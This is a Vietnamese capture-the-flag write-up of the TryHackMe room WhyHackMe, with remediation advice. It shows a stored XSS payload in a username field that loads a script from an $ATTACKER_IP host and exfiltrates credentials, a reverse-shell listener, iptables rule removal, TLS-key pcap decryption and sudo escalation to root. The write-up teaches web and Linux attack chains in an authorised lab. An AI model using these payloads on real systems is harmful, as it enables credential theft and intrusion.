@@ -1,0 +1,267 @@
+---
+title: 'WhyHackMe: Stored XSS in a Username Field Exfiltrates Credentials, TLS Key Decrypts a Hidden Webshell to Root'
+description: 'Lỗ hổng Stored XSS trong trường username cho phép đánh cắp thông tin đăng nhập bị giới hạn localhost, sau đó khôi phục khóa TLS để giải mã pcap và tìm webshell dẫn đến root.'
+date: 2026-11-22
+platform: tryhackme
+room: 'WhyHackMe'
+roomUrl: 'https://tryhackme.com/room/whyhackme'
+difficulty: medium
+tags:
+  - 'web'
+  - 'xss'
+  - 'stored-xss'
+  - 'ftp'
+  - 'linux'
+  - 'privesc'
+  - 'sudo'
+  - 'ssh'
+  - 'pcap'
+vulnClasses:
+  - 'stored cross-site scripting'
+  - 'anonymous ftp write access'
+  - 'insecure sudo configuration'
+  - 'tls private key exposure'
+  - 'firewall misconfiguration'
+translation: done
+draft: false
+---
+
+_Hướng dẫn chi tiết phòng WhyHackMe trên TryHackMe. Một lỗ hổng Stored XSS trong trường username — nơi phần nội dung bình luận được mã hóa HTML nhưng username thì không — cho phép chúng ta đánh cắp thông tin đăng nhập chỉ có thể truy cập từ_ [_localhost_](http://localhost/)_. Từ đó, chúng ta pivot qua SSH, thao tác quy tắc tường lửa để mở cổng bị chặn, khôi phục khóa TLS để giải mã lưu lượng đã bắt, tìm thấy webshell, và leo thang đặc quyền từ www-data với NOPASSWD ALL lên root._
+
+> Flag và thông tin đăng nhập đã được ẩn. WhyHackMe là một phòng thực hành hợp pháp trên TryHackMe; mọi thứ ở đây được thực hiện trên mục tiêu luyện tập được ủy quyền. Các giá trị hiển thị dưới dạng `<redacted>` là thật trên máy nhưng được giấu ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi tấn công**
+
+<Callout type="tldr">
+
+Truy cập FTP ẩn danh lộ file `update.txt` tiết lộ thông tin đăng nhập tại `/dir/pass.txt` — chỉ truy cập được từ [localhost](http://localhost/). Phần bình luận của blog mã hóa nội dung bình luận nhưng **không mã hóa username**, tạo ra lỗ hổng **Stored XSS**. Chúng ta đăng ký user với payload JavaScript làm username, đăng bình luận, và khi admin bot truy cập trang, XSS kích hoạt và đánh cắp `/dir/pass.txt` qua các yêu cầu hình ảnh mã hóa base64. Thông tin giải mã cho phép **đăng nhập SSH với tư cách jack**. Jack có thể chạy `iptables` với sudo — chúng ta mở khóa cổng 41312 (dịch vụ HTTPS ẩn). Một file pcap và ghi chú khẩn cấp trong `/opt` mô tả vụ xâm nhập trước đó. Chúng ta khôi phục **khóa TLS** từ cấu hình Apache, giải mã pcap trong Wireshark, và tìm thấy webshell. Qua webshell chúng ta lấy reverse shell là `www-data`, người có đặc quyền sudo **NOPASSWD ALL** → root.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+Quét toàn bộ cổng phát hiện bốn dịch vụ:
+
+```text
+PORT      STATE    SERVICE VERSION
+21/tcp    open     ftp     vsftpd 3.0.3
+22/tcp    open     ssh     OpenSSH 8.2p1 Ubuntu
+80/tcp    open     http    Apache httpd 2.4.41
+41312/tcp filtered unknown
+```
+
+FTP cho phép đăng nhập ẩn danh. HTTP phục vụ một blog đơn giản với chức năng đăng nhập, đăng ký và bình luận. Cổng 41312 bị lọc — bị chặn bởi quy tắc tường lửa mà chúng ta sẽ xử lý sau.
+
+### **Lỗ hổng: Stored XSS qua trường username**
+
+<Callout type="insight">
+
+Phần bình luận của blog tại `/blog.php` mã hóa HTML **nội dung bình luận** (`<` → `&lt;`), nhưng hiển thị **username của người bình luận** trực tiếp vào trang mà không có bất kỳ mã hóa hay kiểm tra nào. Vì chúng ta kiểm soát username khi đăng ký, chúng ta có thể inject JavaScript tùy ý sẽ kích hoạt mỗi khi ai đó xem bình luận — Stored XSS kinh điển.
+
+Admin bot truy cập blog thường xuyên ("I check every post"), biến đây thành trigger đáng tin cậy cho việc đánh cắp dữ liệu.
+
+</Callout>
+
+### **Bước 1 — FTP ẩn danh và gợi ý từ update.txt**
+
+Đăng nhập FTP ẩn danh tiết lộ một file duy nhất:
+
+```text
+ftp -A $IP
+# đăng nhập anonymous → 230 Login successful
+get update.txt
+```
+
+Nội dung file:
+
+```text
+Hey I just removed the old user mike because that account was compromised
+and for any of you who wants the creds of new account visit
+127.0.0.1/dir/pass.txt and don't worry this file is only accessible by
+localhost(127.0.0.1), so nobody else can view it except me or people
+with access to the common account.
+- admin
+```
+
+Điểm mấu chốt: `/dir/pass.txt` chứa thông tin đăng nhập hợp lệ nhưng bị giới hạn chỉ truy cập từ [localhost](http://localhost/). Chúng ta cần một cách để lấy nó từ góc nhìn của server.
+
+### **Bước 2 — Xác nhận vector XSS qua trường username**
+
+Liệt kê thư mục với Gobuster tìm thấy `/blog.php`, `/login.php`, `/register.php`, và thư mục `/dir` (403 forbidden — xác nhận giới hạn [localhost](http://localhost/)).
+
+Nội dung bình luận được mã hóa HTML, nên inject thẻ `<script>` vào đó thất bại:
+
+```text
+<br><h2>Name: test<br>Comment: &lt;script&gt;alert(1);&lt;/script&gt;</h2><br>
+```
+
+Nhưng đăng ký user với `<script>alert(1);</script>` làm **username**, sau đó đăng bất kỳ bình luận nào, chứng minh XSS kích hoạt — username được render mà không qua xử lý.
+
+### **Bước 3 — Đánh cắp /dir/pass.txt qua XSS**
+
+Chúng ta sử dụng [script đánh cắp dữ liệu của TrustedSec](https://trustedsec.com/blog/simple-data-exfiltration-through-xss):
+
+1. Gửi yêu cầu XHR `GET` đến `/dir/pass.txt` (từ ngữ cảnh [localhost](http://localhost/) của admin)
+2. Mã hóa base64 kết quả
+3. Gửi dữ liệu ra ngoài qua các yêu cầu `Image()` đến web server của chúng ta
+
+Host script trên máy tấn công:
+
+```text
+python3 -m http.server 9000
+```
+
+Đăng ký user mới với payload làm username:
+
+```text
+<script src=http://$ATTACKER_IP:9000/exfil.js></script>
+```
+
+Đăng nhập, đăng bình luận trên `/blog.php` (chặn bằng Burp Suite để tránh tự kích hoạt XSS), và chờ. Khi admin bot truy cập:
+
+```text
+10.x.x.x - - "GET /exfil.js HTTP/1.1" 200 -
+10.x.x.x - - "GET /exfil/LAST/<base64-chunk>.jpg HTTP/1.1" 404 -
+```
+
+Giải mã base64 từ đường dẫn request:
+
+```text
+echo '<base64-chunk>' | base64 -d
+# → jack:<redacted>
+```
+
+Bây giờ chúng ta có thông tin SSH của `jack`.
+
+### **Bước 4 — SSH với tư cách jack và liệt kê ban đầu**
+
+```text
+ssh jack@$IP
+# mật khẩu: <redacted>
+cat ~/user.txt
+# → <redacted>
+```
+
+Liệt kê với tư cách jack cho thấy:
+
+- **sudo -l**: jack có thể chạy `/usr/sbin/iptables` với quyền root
+- **/opt/capture.pcap**: bản ghi mạng từ vụ xâm nhập trước đó
+- **/opt/urgent.txt**: giải thích rằng kẻ tấn công đã đặt file trong `/usr/lib/cgi-bin/`, và cổng 41312 đã bị chặn bằng iptables như biện pháp tạm thời
+- **/usr/lib/cgi-bin/**: thuộc nhóm `h4ck3d`, jack không thể truy cập
+
+### **Bước 5 — Mở khóa cổng 41312 với sudo iptables**
+
+Quy tắc iptables cho thấy cổng 41312 bị chặn rõ ràng:
+
+```text
+sudo /usr/sbin/iptables -L --line-numbers
+# Chain INPUT:
+# 1  DROP  tcp  --  anywhere  anywhere  tcp dpt:41312
+```
+
+Xóa quy tắc chặn và cho phép cổng:
+
+```text
+sudo /usr/sbin/iptables -D INPUT 1
+sudo /usr/sbin/iptables -I INPUT -p tcp --dport 41312 -j ACCEPT
+```
+
+Nmap xác nhận cổng đã mở — chạy Apache HTTPS:
+
+```text
+nmap -sC -sV -p 41312 $IP
+# 41312/tcp open http Apache httpd 2.4.41
+# Service Info: Host: www.example.com
+```
+
+### **Bước 6 — Khôi phục khóa TLS và giải mã pcap**
+
+Lưu lượng pcap trên cổng 41312 được mã hóa TLS. Cấu hình Apache tiết lộ vị trí khóa riêng tư:
+
+```text
+cat /etc/apache2/sites-available/000-default.conf
+# SSLCertificateKeyFile /etc/apache2/certs/apache.key
+```
+
+Khóa có thể đọc bởi tất cả mọi người:
+
+```text
+ls -al /etc/apache2/certs/apache.key
+# -rw-r--r-- 1 root root 3272 ...
+```
+
+Tải xuống qua SCP hoặc Python HTTP server tạm thời. Import vào Wireshark:
+
+**Edit → Preferences → TLS → RSA keys list → Edit** → thêm khóa cho IP mục tiêu trên cổng 41312.
+
+Sau khi giải mã, lọc theo HTTP tiết lộ các yêu cầu đến một **webshell** trong `/cgi-bin/` trên cổng 41312.
+
+### **Bước 7 — Webshell đến root**
+
+Truy cập webshell qua HTTPS trên cổng 41312. Dùng nó để tạo reverse shell:
+
+```text
+nc -lvnp 4444
+# → kết nối từ mục tiêu
+# uid=33(www-data) gid=1003(h4ck3d) groups=1003(h4ck3d)
+```
+
+Nâng cấp shell và kiểm tra đặc quyền sudo:
+
+```text
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+export TERM=xterm
+# Ctrl+Z → stty raw -echo;fg
+
+sudo -l
+# User www-data may run the following commands:
+#   (ALL : ALL) NOPASSWD: ALL
+```
+
+`www-data` có sudo không giới hạn không cần mật khẩu — leo thang lên root:
+
+```text
+sudo su root
+cat /root/root.txt
+# → <redacted>
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Cao — CVSS 3.1 8.8** (`AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`). Chuỗi tấn công chỉ cần tương tác tối thiểu của người dùng (lượt truy cập tự động của admin bot) và dẫn đến chiếm quyền toàn bộ hệ thống:
+
+- **Stored XSS** — thực thi JavaScript tùy ý trong phiên trình duyệt của admin, cho phép đánh cắp dữ liệu từ tài nguyên bị giới hạn [localhost](http://localhost/).
+- **Đánh cắp thông tin đăng nhập** — thông tin SSH được đánh cắp từ file mà nhà phát triển cho rằng an toàn nhờ giới hạn [localhost](http://localhost/).
+- **Lộ khóa TLS** — file khóa đọc được bởi tất cả cho phép giải mã toàn bộ lưu lượng quá khứ và tương lai trên cổng 41312.
+- **Chiếm quyền root hoàn toàn** — webshell của kẻ tấn công chạy với tư cách www-data với sudo không giới hạn, trao quyền kiểm soát hoàn toàn hệ thống.
+
+</Callout>
+
+### **Khuyến nghị khắc phục — phá vỡ từng mắt xích**
+
+<Callout type="fix">
+
+1. **Làm sạch toàn bộ output do người dùng kiểm soát.** Mã hóa HTML cho username khi render giống như nội dung bình luận. Mã hóa output phải áp dụng cho mọi giá trị do người dùng kiểm soát, không chỉ những cái rõ ràng.
+2. **Không dựa vào giới hạn** [**localhost**](http://localhost/) **cho file nhạy cảm.** `/dir/pass.txt` chỉ cách một lỗ XSS là bị lộ. Lưu thông tin đăng nhập trong secret manager hoặc ít nhất yêu cầu xác thực.
+3. **Giới hạn quyền file khóa TLS.** `chmod 600` và thuộc `root:ssl-cert`. Khóa riêng tư đọc được bởi tất cả làm vô hiệu hóa mục đích của mã hóa.
+4. **Xóa webshell và kiểm tra cgi-bin.** Cửa hậu của kẻ tấn công được giữ nguyên với chỉ một quy tắc tường lửa làm biện pháp giảm thiểu — một quy tắc mà bất kỳ user nào có sudo iptables đều có thể xóa.
+5. **Nguyên tắc đặc quyền tối thiểu cho sudo.** Cả `iptables` cho jack lẫn `NOPASSWD: ALL` cho www-data đều không nên tồn tại trong môi trường production.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **XSS không chỉ nằm ở ô bình luận.** Bất kỳ giá trị nào do người dùng kiểm soát đến được DOM — username, trường hồ sơ, tên file — đều là điểm injection tiềm năng. Mã hóa tất cả khi render.
+- [**Localhost**](http://localhost/) **≠ an toàn.** Yêu cầu từ XSS payload chạy trong ngữ cảnh trình duyệt của nạn nhân, vốn nhìn server như [localhost](http://localhost/). Giới hạn [localhost](http://localhost/) chỉ chặn truy cập trực tiếp từ bên ngoài, không chặn được yêu cầu từ XSS.
+- **Lưu lượng mã hóa chỉ an toàn bằng khóa của nó.** Khóa TLS riêng tư đọc được bởi tất cả nghĩa là mọi gói tin đều như bản rõ với bất kỳ ai trên máy.
+- **Biện pháp giảm thiểu tạm thời trở thành bề mặt tấn công vĩnh viễn.** Một cổng bị chặn với ghi chú "sửa sau" là quả bom hẹn giờ — đặc biệt khi người dùng có sudo truy cập tường lửa.
+
+Cảm ơn bạn đã đọc. WhyHackMe là một chuỗi tấn công thú vị liên kết vector XSS tinh tế, đánh cắp thông tin qua giới hạn [localhost](http://localhost/), giải mã lưu lượng, và webshell còn sót lại thành chiếm quyền root hoàn toàn — nhắc nhở rằng "phòng thủ nhiều lớp" chỉ hoạt động khi mọi lớp đều giữ vững.
